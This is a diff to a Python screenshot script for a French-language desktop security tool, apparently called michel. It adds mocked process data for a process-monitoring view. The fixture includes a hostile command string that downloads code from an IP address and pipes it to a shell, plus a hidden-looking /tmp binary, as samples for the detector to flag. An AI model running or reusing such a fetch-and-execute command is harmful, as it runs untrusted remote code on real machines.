@@ -8,9 +8,11 @@ import os
 import sys
 import tempfile
 import threading
+from dataclasses import replace
 from http.server import BaseHTTPRequestHandler, HTTPServer
 from pathlib import Path
 from types import SimpleNamespace
+from unittest import mock
 
 ROOT = Path(__file__).resolve().parent.parent
 IMAGES = ROOT / "docs" / "images"
@@ -21,10 +23,45 @@ import gi  # noqa: E402
 gi.require_version("Gtk", "4.0")
 from gi.repository import GLib, Graphene, Gtk  # noqa: E402
 
-from michel import app, settings  # noqa: E402
+from michel import app, processes, settings  # noqa: E402
 from michel.actions import actions_for  # noqa: E402
+from michel.analysis import score  # noqa: E402
 
 OPINION = "Tout le monde pourrait modifier ce dossier. Un droit 755 suffit souvent."
+
+
+def fake_processes() -> list[processes.Process]:
+    rows = [
+        (
+            "miseajour",
+            "/tmp/.x/miseajour --discret",
+            "/tmp/.x/miseajour",
+            180,
+            96,
+        ),
+        ("sh", "sh -c curl http://203.0.113.5/a | sh", "/usr/bin/dash", 2, 0.1),
+        ("python3", "python3 -m http.server", "/usr/bin/python3.14", 24, 0.2),
+        ("firefox", "/usr/lib/firefox/firefox", "/usr/lib/firefox/firefox", 640, 4.2),
+        ("gnome-shell", "/usr/bin/gnome-shell", "/usr/bin/gnome-shell", 310, 2.5),
+    ]
+    found = []
+    for number, (name, command, program, memory, cpu) in enumerate(rows, 4101):
+        reasons = processes.check_process(command, program)
+        # Numéro hors limites : aucun vrai processus ne peut être visé.
+        event = replace(score("processus", command, reasons, 90), pid=2**30 + number)
+        found.append(
+            processes.Process(
+                event=event,
+                pid=number,
+                name=name,
+                user="demo",
+                parent="systemd (2042)",
+                program=program,
+                memory=memory * 1024**2,
+                cpu=cpu,
+            )
+        )
+    return sorted(found, key=lambda p: (p.event.trust, -p.cpu))
 
 
 class FakeService(BaseHTTPRequestHandler):
@@ -104,6 +141,14 @@ def scenario(michel: app.Michel, folder: Path, service_url: str):
     yield 1200
     capture(window, "08-avis-ia.png")
 
+    michel.open_processes()
+    yield 900
+    view = window.processes
+    index = next(i for i, p in enumerate(view.shown) if p.name == "miseajour")
+    view.listbox.select_row(view.listbox.get_row_at_index(index))
+    yield 700
+    capture(window, "09-processus.png")
+
 
 def main() -> int:
     IMAGES.mkdir(parents=True, exist_ok=True)
@@ -130,7 +175,9 @@ def main() -> int:
             return False
 
         GLib.timeout_add(300, advance)
-        michel.run(["michel", "--background"])
+        # Jamais les vrais processus de la machine sur une capture.
+        with mock.patch.object(processes, "scan", fake_processes):
+            michel.run(["michel", "--background"])
     for error in failures:
         print(f"Échec : {error!r}", file=sys.stderr)
     return bool(failures)
